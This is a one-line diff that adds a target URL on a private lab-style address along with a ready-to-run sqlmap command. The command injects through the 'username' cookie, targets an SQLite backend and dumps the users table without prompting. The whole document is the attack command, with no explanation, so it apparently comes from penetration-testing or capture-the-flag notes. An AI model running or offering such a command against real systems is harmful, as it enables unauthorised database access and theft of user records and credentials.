@@ -1,0 +1,1 @@
+http://10.42.77.10/user.php (GET)  # sqlmap.py -u http://10.42.77.10/user.php --cookie=username* --dbms=sqlite -T users --dump --batch
